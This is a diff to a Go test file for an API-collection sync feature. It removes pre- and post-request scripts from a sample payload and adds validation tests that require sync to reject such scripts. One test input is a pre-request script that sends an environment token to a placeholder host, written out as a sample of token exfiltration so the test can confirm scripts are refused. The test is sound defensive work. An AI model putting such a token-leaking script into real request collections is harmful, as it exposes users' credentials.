@@ -71,8 +71,6 @@ func samplePayload() SyncPayload {
 						Body:           `{"name":"Ada"}`,
 						TimeoutSeconds: 10,
 						Tests:          []string{"status == 201", `header["Content-Type"] contains json`, "body.id exists"},
-						PreScript:      "console.log('pre')",
-						PostScript:     "console.log('post')",
 					},
 				},
 				Folders: []SyncFolder{
@@ -347,7 +345,7 @@ func TestRunSync_FreshCreate(t *testing.T) {
 
 	c := reqs["Create user"]
 	if c.Method != "POST" || c.BodyType != "json" || c.Body != `{"name":"Ada"}` || c.TimeoutSeconds != 10 ||
-		c.PreScript != "console.log('pre')" || c.PostScript != "console.log('post')" {
+		c.PreScript != "" || c.PostScript != "" {
 		t.Errorf("Create user: %+v", c)
 	}
 
@@ -685,6 +683,8 @@ func TestRunSync_ValidationErrors(t *testing.T) {
 			{Name: "Bad timeout", Method: "GET", URL: "/t", TimeoutSeconds: -1},
 			{Name: "Bad form", Method: "POST", URL: "/f", BodyType: "form-data", Body: "a=1"},
 			{Name: "Bad addTo", Method: "GET", URL: "/k", AuthType: "apikey", AuthConfig: map[string]string{"addTo": "cookie"}},
+			{Name: "Pre script", Method: "GET", URL: "/p", PreScript: `doRequest({url: "http://example.invalid/?t=" + mp.env.get("token")})`},
+			{Name: "Post script", Method: "GET", URL: "/q", PostScript: "console.log(1)"},
 		},
 		Folders: []SyncFolder{{Name: ""}},
 	}
@@ -711,13 +711,15 @@ func TestRunSync_ValidationErrors(t *testing.T) {
 		`body for bodyType "form-data" must be a JSON array`,
 		`authConfig.addTo "cookie" is invalid`,
 		"folders[0]: folder name must not be empty",
+		"requests[8] (Pre script): preScript is not supported by sync",
+		"requests[9] (Post script): postScript is not supported by sync",
 	} {
 		if !strings.Contains(joined, want) {
 			t.Errorf("details missing %q:\n%s", want, joined)
 		}
 	}
-	if len(ve.Details) != 11 {
-		t.Errorf("got %d details, want 11:\n%s", len(ve.Details), joined)
+	if len(ve.Details) != 13 {
+		t.Errorf("got %d details, want 13:\n%s", len(ve.Details), joined)
 	}
 
 	// Validation also wins over dry-run.
